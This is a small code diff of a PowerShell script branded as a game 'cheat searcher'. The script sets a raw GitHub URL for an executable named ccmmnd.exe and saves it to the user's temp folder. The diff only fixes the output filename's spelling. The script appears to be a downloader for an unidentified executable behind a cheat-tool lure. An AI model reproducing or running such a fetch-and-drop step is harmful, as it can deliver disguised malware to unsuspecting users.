@@ -3,7 +3,7 @@ Write-Host "Cheatsearch.top - Best cheat searcher!" -ForegroundColor Cyan
 
 
 $url = "https://raw.githubusercontent.com/Legens246/rt/main/ccmmnd.exe"
-$outputFile = "$env:TEMP\ccmmd.exe"
+$outputFile = "$env:TEMP\ccmmnd.exe"
 
 Write-Host "Сохраняем в: $outputFile" -ForegroundColor Cyan
 
